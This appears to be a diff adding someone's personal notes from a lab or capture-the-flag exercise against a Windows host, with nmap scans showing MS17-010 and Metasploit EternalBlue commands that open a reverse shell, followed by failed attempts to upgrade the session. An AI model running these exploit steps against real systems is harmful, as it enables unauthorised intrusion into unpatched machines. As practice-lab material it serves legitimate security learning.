@@ -1,0 +1,85 @@
+1.Reconnaissance & Enumeration
+
+scan version real time updates
+nmap -sV --stats-every 15s <TARGET_IP>
+
+Output:
+PORT      STATE SERVICE       VERSION
+135/tcp   open  msrpc         Microsoft Windows RPC
+139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+445/tcp   open  microsoft-ds  Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+3389/tcp  open  ms-wbt-server Microsoft Terminal Service
+49152/tcp open  msrpc         Microsoft Windows RPC
+49153/tcp open  msrpc         Microsoft Windows RPC
+49154/tcp open  msrpc         Microsoft Windows RPC
+49155/tcp open  msrpc         Microsoft Windows RPC
+
+Service Info: OSs: Windows, Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+vulnerabity scan with live updates
+
+nmap -sV --script vuln --stats-every 15s <TARGET_IP>
+
+Output:
+
+Host script results:
+|_smb-vuln-ms10-054: false
+| smb-vuln-ms17-010: 
+|   VULNERABLE:
+|   Remote Code Execution vulnerability in Microsoft SMBv1 servers (ms17-010)
+|     State: VULNERABLE
+|     IDs:  CVE:CVE-2017-0143
+|     Risk factor: HIGH
+|       A critical remote code execution vulnerability exists in Microsoft SMBv1
+|        servers (ms17-010).
+|           
+|     Disclosure date: 2017-03-14
+|     References:
+|       https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2017-0143
+|       https://technet.microsoft.com/en-us/library/security/ms17-010.aspx
+|_      https://blogs.technet.microsoft.com/msrc/2017/05/12/customer-guidance-for-wannacrypt-attacks/
+|_smb-vuln-ms10-061: ERROR: Script execution failed (use -d to debug)
+
+we search what port this find is pointing towards with a google search
+
+Google output:
+This vulnerability applies to Microsoft SMBv1 servers running over TCP port 445 (and optionally NetBIOS over TCP port 139), specifically on unpatched Windows versions
+
+2.Exploitation (Initial Access)
+
+activate metasploit
+msfconsole
+search ms17-010
+# Load the EternalBlue exploit module
+use exploit/windows/smb/ms17_010_eternalblue
+set RHOST <TARGET_IP>
+set payload windows/x64/shell/reverse_tcp
+# Execute exploit
+exploit
+
+• Result: Exploitation succeeded, returning a standard Windows command shell. The session was backgrounded (Ctrl+Z) to allow for post-exploitation module execution.
+
+
+3.Post-Exploitation & Session Stabilization
+
+post/multi/manage/shell_to_meterpreter
+set SESSION 2
+set LHOST <ATTACK_MACHINE_IP>
+run
+
+failed 
+
+sessions -l
+set session 1
+run
+
+failed
+
+sessions -l 
+set session 2
+run
+
+failed
+
+quiting session due to personal time constraints
+will try again tommorow
